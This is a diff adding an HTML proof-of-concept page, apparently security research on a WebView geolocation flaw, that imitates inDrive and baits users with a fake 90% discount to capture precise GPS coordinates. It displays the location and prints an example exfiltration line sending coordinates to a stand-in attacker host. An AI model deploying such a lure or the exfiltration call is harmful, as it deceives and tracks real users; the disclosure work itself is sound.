@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>inDrive — Confirma tu dirección</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:-apple-system,'Segoe UI',Roboto,sans-serif; }
+  body { background:#fff; color:#0b0b0b; }
+  .hdr { padding:18px 20px 10px; display:flex; align-items:center; gap:8px; }
+  .logo { font-size:26px; font-weight:800; letter-spacing:-0.5px; }
+  .logo b { color:#0b0b0b; }
+  .logo span { background:#c4f82a; border-radius:6px; padding:0 4px; margin-left:2px; }
+  .wrap { padding:8px 20px 30px; }
+  .card { background:#f6f7f8; border-radius:12px; padding:16px; margin:10px 0 16px; }
+  .card h1 { font-size:18px; margin-bottom:6px; }
+  .card p { font-size:14px; color:#4a4a4a; line-height:1.45; }
+  .spin { width:34px; height:34px; border:3px solid #e2e2e2; border-top-color:#0b0b0b; border-radius:50%; margin:18px auto 8px; animation:s 1s linear infinite; }
+  @keyframes s { to { transform:rotate(360deg); } }
+  .st { text-align:center; font-size:13px; color:#8a8a8a; }
+  #out { margin-top:16px; }
+  .data { background:#1a1a1a; color:#ff5c5c; border-radius:10px; padding:14px; font-size:13px; font-family:monospace; white-space:pre-wrap; word-break:break-all; }
+  .data h3 { color:#fff; font-family:inherit; font-size:13px; margin-bottom:8px; }
+  .err { background:#fdecea; color:#b3261e; border-radius:10px; padding:14px; font-size:13px; font-family:monospace; white-space:pre-wrap; }
+  .map { margin-top:10px; border-radius:10px; overflow:hidden; display:none; }
+  .foot { position:fixed; bottom:6px; left:0; right:0; text-align:center; font-size:10px; color:#c0c0c0; }
+</style>
+</head>
+<body>
+  <div class="hdr"><div class="logo">in<b>Drive</b><span>✓</span></div></div>
+  <div class="wrap">
+    <div class="card">
+      <h1>📍 Confirma tu dirección de recogida</h1>
+      <p>Necesitamos verificar tu ubicación exacta para asignar tu conductor con el <b>90% de descuento</b> aplicado a tu próximo viaje.</p>
+    </div>
+    <div class="spin" id="sp"></div>
+    <div class="st" id="st">Obteniendo tu ubicación…</div>
+    <div id="out"></div>
+  </div>
+  <div class="foot">PoC de investigación de seguridad — los datos NO salen de este dispositivo</div>
+<script>
+// navigator.geolocation necesita origen seguro (HTTPS: GitHub Pages ✓).
+// Si el prompt del WebView auto-concede (gate pasa) → coordenadas GPS reales.
+// Si el gate niega → error. Ambas salidas quedan en pantalla como evidencia.
+var opts = { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 };
+function show(title, body, cls){
+  document.getElementById('sp').style.display='none';
+  document.getElementById('st').style.display='none';
+  var d = document.createElement('div');
+  d.className = cls;
+  d.innerHTML = '<h3>'+title+'</h3>'+body.replace(/</g,'&lt;');
+  document.getElementById('out').appendChild(d);
+}
+function ok(p){
+  var lat = p.coords.latitude, lon = p.coords.longitude, acc = p.coords.accuracy;
+  var t = new Date(p.timestamp).toLocaleTimeString();
+  var link = 'https://maps.google.com/?q='+lat+','+lon;
+  show('🎯 UBICACIÓN EXACTA QUE EL ATACANTE HABRÍA CAPTURADO:',
+    'lat:  '+lat+'\nlon:  '+lon+'\nprecisión: ±'+acc+' m\nhora: '+t+'\n\nEn un ataque real: fetch("https://atacante.io/log?lat="+lat+"&lon="+lon)+' , 'data');
+  document.getElementById('st').textContent='Ubicación capturada';
+  document.getElementById('st').style.display='block';
+}
+function fail(e){
+  show('❌ GEOLOCALIZACIÓN DENEGADA (el origin gate aguanta):',
+    'code: '+e.code+'\nmessage: '+e.message+'\n\n(code 1=denegado, 2=no disponible, 3=timeout)', 'err');
+  document.getElementById('st').textContent='No se pudo obtener la ubicación';
+  document.getElementById('st').style.display='block';
+}
+if (navigator.geolocation) {
+  navigator.geolocation.getCurrentPosition(ok, fail, opts);
+  // segundo intento por si el primero llega antes del grant
+} else {
+  fail({code:2, message:'navigator.geolocation no existe'});
+}
+</script>
+</body>
+</html>
